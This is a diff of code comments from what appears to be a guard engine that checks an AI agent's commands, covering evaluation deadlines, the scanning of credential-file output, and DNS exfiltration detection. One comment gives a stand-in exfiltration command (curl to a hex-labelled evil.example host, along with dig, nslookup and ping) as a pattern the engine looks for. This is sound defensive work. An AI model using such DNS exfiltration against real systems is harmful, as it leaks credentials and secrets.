@@ -132,8 +132,14 @@
 // implicit allow. The deadline is wall-clock time: when it expires, the
 // candidate rules not yet evaluated for that event are skipped and
 // Result.Timeout is set, whatever the reason the time went (a slow rule, or
-// a process that was not scheduled). It exists to bound an agent's wait;
-// a caller that nobody waits on sets a larger Options.Deadline
+// a process that was not scheduled). Feature extraction (features.Compute)
+// and the session scans run before the rules and count against it, but
+// feature extraction cannot be interrupted (the shell parser's own budgets
+// bound it): an event whose extraction alone outlasts the deadline is
+// answered when extraction ends, with no rule evaluated, Result.Timeout
+// set and ask if a guard rule could have applied. The deadline exists to
+// bound an agent's wait; a caller that nobody waits on sets a larger
+// Options.Deadline
 // (internal/engine uses 5 s outside hook mode) and should report a
 // Result.Timeout, because the skipped rules may have fired. Eval never
 // panics; an internal failure answers ask for an event a guard rule could
@@ -182,7 +188,17 @@
 // is JSON (a hook's result object, an MCP reply, JSON Lines), also from
 // each of its string values read as text of its own, two levels of JSON
 // inside a string included; the walk reads at most the first 256 KiB of
-// document and 4,096 string values.
+// document and 4,096 string values. Only the output of a credential-class
+// read is read this way, and the walk is paid for there: measured on a
+// loaded 4-vCPU machine, a hook evaluation of a command that prints a
+// credential file of flat JSON at the 4,096-value bound took about 12 to
+// 16 ms longer at the median than reading the same output as text alone
+// (about 25 % of the evaluation), and a key file of a few KiB well under
+// 1 ms longer. A line with neither ':' nor '=' is not matched against the
+// setting pattern, which needs one of them. A URL read as text of its own
+// ("https://host/path", as a JSON value is) is not the setting "https":
+// it is a location like any other, and is remembered only when a part of
+// it reads as generated.
 // Host names are scanned label by label for DNS exfiltration (curl
 // https://<hex>.evil.example/, dig, nslookup, ping): every label, labels
 // over 63 bytes also in 63-byte pieces, runs of up to 16 consecutive pieces
